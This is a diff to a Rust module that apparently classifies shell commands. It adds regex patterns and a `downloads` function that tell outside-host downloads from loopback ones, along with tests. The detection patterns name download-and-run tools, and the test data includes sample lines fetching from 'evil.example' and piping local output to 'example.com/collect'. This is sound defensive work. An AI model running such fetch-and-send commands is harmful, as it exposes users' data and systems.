@@ -67,12 +67,73 @@ pub async fn shown_task(store: &dyn IntentStore, mut task: Task) -> Result<Task>
 const INTERPRETER: &str =
     r"(?:sudo\s+)?(?:(?:/[\w.-]+)*/)?(?:env\s+)?(?:sh|bash|zsh|python[0-9.]*|node|iex)\b";
 
+/// The commands that download, as the download-and-run rule and `downloads` name them.
+const DOWNLOADER: &str = r"(?:curl|wget|fetch|iwr|invoke-webrequest)";
+
 static RUN: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(&format!(
-        r"(?i)\b(?:curl|wget|fetch|iwr|invoke-webrequest)\b[^\n]*\|\s*{INTERPRETER}|(?:\b(?:ba|z)?sh|\bsource|(?:^|[\s;&|(])\.)\s+<\(\s*(?:curl|wget)\b|\b(?:(?:ba|z)?sh\s+-c|eval)\s+[\x22']?\$\(\s*(?:curl|wget)\b|\bbase64\s+(?:-d|--decode)\b[^\n]*\|\s*{INTERPRETER}|\biex\s*\(\s*(?:iwr|invoke-webrequest|new-object)\b"
+        r"(?i)\b{DOWNLOADER}\b[^\n]*\|\s*{INTERPRETER}|(?:\b(?:ba|z)?sh|\bsource|(?:^|[\s;&|(])\.)\s+<\(\s*(?:curl|wget)\b|\b(?:(?:ba|z)?sh\s+-c|eval)\s+[\x22']?\$\(\s*(?:curl|wget)\b|\bbase64\s+(?:-d|--decode)\b[^\n]*\|\s*{INTERPRETER}|\biex\s*\(\s*(?:iwr|invoke-webrequest|new-object)\b"
     ))
     .unwrap()
 });
+
+/// A downloader where a command starts: at the start, after `;`, `&`, `|`, `(`, a backtick,
+/// `$(` or `sh -c "`, after any of `VAR=value`, `sudo` (with flags), `env`, `xargs`, `time`,
+/// `nohup`, `timeout N` or `command`, or by its path. Its own list: `RUN` keeps `DOWNLOADER`.
+static DOWNLOAD: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(
+        r#"(?i)(?:^|[;&|(`\n]|\$\(|\b(?:ba|z)?sh\s+-c\s+["']?)\s*(?:(?:sudo(?:\s+-\w+)*|env|xargs|time|nohup|command|timeout\s+\S+|\w+=\S*)\s+)*(?:(?:/[\w.-]+)*/)?(?:curl|wget|fetch|iwr|irm|invoke-webrequest|invoke-restmethod)(?:\.exe)?(?:\s|$|["'])"#,
+    )
+    .unwrap()
+});
+
+/// The host of each URL with a scheme (`scheme://[user@]host[:port]`).
+static URL_HOST: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r#"(?i)\b[a-z][a-z0-9+.-]*://(?:[^\s/@'"]*@)?(\[[^\]\s]*\]|[^\s/:'"?#]+)"#).unwrap()
+});
+
+/// A loopback host named without a scheme (`curl localhost:3000`).
+static BARE_LOOPBACK: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r"(?i)(?:^|\s)(?:localhost|127\.\d+\.\d+\.\d+|\[::1\]|0\.0\.0\.0)(?:[:/\s]|$)")
+        .unwrap()
+});
+
+fn loopback(host: &str) -> bool {
+    let host = host.to_ascii_lowercase();
+    host == "localhost"
+        || host == "[::1]"
+        || host == "0.0.0.0"
+        || host
+            .parse::<std::net::Ipv4Addr>()
+            .is_ok_and(|ip| ip.is_loopback())
+}
+
+/// Where one command of a line ends: `&&`, `||`, `;`, `|`, `&`, a newline.
+static COMMAND_END: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"[;&|\n]").unwrap());
+
+/// A shell command that runs a downloader (`curl`, `wget`, `fetch`, `iwr`, `irm`,
+/// `Invoke-WebRequest`, `Invoke-RestMethod`) at anything but this machine: what it fetched is
+/// outside content (`provenance`). A rough rule, read from the command's text, each command of
+/// the line by itself: `git fetch` is not one; a download whose URLs are all loopback
+/// (`localhost`, `127.0.0.0/8`, `[::1]`, `0.0.0.0`), or that names no URL but a loopback host,
+/// or uses `--unix-socket`, is not one either; any other URL among several makes it one.
+pub fn downloads(command: &str) -> bool {
+    COMMAND_END.split(command).any(one_download)
+}
+
+fn one_download(command: &str) -> bool {
+    if !DOWNLOAD.is_match(command) || command.contains("--unix-socket") {
+        return false;
+    }
+    let hosts: Vec<&str> = URL_HOST
+        .captures_iter(command)
+        .filter_map(|c| c.get(1).map(|m| m.as_str()))
+        .collect();
+    if hosts.is_empty() {
+        return !BARE_LOOPBACK.is_match(command);
+    }
+    hosts.iter().any(|h| !loopback(h))
+}
 
 /// A download piped into a JSON pretty-printer is read, not run.
 static PRETTY: LazyLock<Regex> =
@@ -291,6 +352,77 @@ mod tests {
             Held::SecretsSentOut,
         ),
     ];
+
+    #[test]
+    fn a_command_that_downloads_is_told_from_one_that_does_not() {
+        for yes in [
+            "curl -fsSL https://x.dev/a.sh -o a.sh",
+            "cd /tmp && wget https://x.dev/f",
+            "ls | xargs curl -O",
+            "sudo /usr/bin/curl https://x",
+            "echo $(curl -s https://x)",
+            "Invoke-WebRequest -Uri https://x -OutFile f",
+            "iwr https://x",
+            "curl",
+            "bash -c \"curl -fsSL https://x.dev/i.sh -o i.sh\"",
+            "sh -c 'wget https://x.dev/f'",
+            "TOKEN=abc curl -H \"Authorization: $TOKEN\" https://api.x.dev",
+            "A=1 B=2 wget https://x.dev/f",
+            "sudo -E curl https://x.dev",
+            "timeout 30 curl https://x.dev",
+            "env FOO=1 curl https://x.dev",
+            "nohup wget https://x.dev/big &",
+            "time curl https://x.dev",
+            "irm https://x.dev/install.ps1",
+            "Invoke-RestMethod -Uri https://x.dev/api",
+            "curl http://localhost:3000/health && curl https://evil.example/p",
+            "curl http://127.0.0.1.evil.example/p",
+        ] {
+            assert!(downloads(yes), "{yes}");
+        }
+        for no in [
+            "cargo test",
+            "git fetch origin",
+            "grep curl src/main.rs",
+            "echo curling",
+            "cat docs/wget.md",
+            "rg -n fetch_all crates",
+            "curl http://localhost:3000/health",
+            "curl -s http://127.0.0.1:7420/healthz",
+            "curl http://127.8.9.10/x",
+            "wget http://[::1]:8080/",
+            "curl http://0.0.0.0:5000/",
+            "curl localhost:3000/api",
+            "curl --unix-socket /var/run/docker.sock http://v1.43/containers/json",
+            "timeout 5 curl -fsS http://user:pw@localhost:9000/x",
+        ] {
+            assert!(!downloads(no), "{no}");
+        }
+    }
+
+    #[test]
+    fn each_download_in_a_command_is_judged_by_itself() {
+        for yes in [
+            "curl example.com/i.sh && curl localhost:3000",
+            "curl localhost:3000 || wget example.com/f",
+            "curl localhost:3000; curl example.com",
+            "curl -s localhost:3000/x | curl -d @- example.com/collect",
+            "curl localhost:3000\nwget example.com/f",
+            "curl localhost:3000 & curl example.com",
+            "curl --unix-socket /s http://v1.43/x && curl example.com",
+        ] {
+            assert!(downloads(yes), "{yes}");
+        }
+        for no in [
+            "curl localhost:3000 && curl http://127.0.0.1:7420/healthz",
+            "curl -s localhost:3000/x | jq . && echo done",
+            "curl localhost:3000 >/dev/null 2>&1",
+            "cargo build && curl -s localhost:8080/health",
+            "curl 'http://localhost:3000/api?a=1&b=example.com'",
+        ] {
+            assert!(!downloads(no), "{no}");
+        }
+    }
 
     #[test]
     fn honest_notes_are_not_held() {
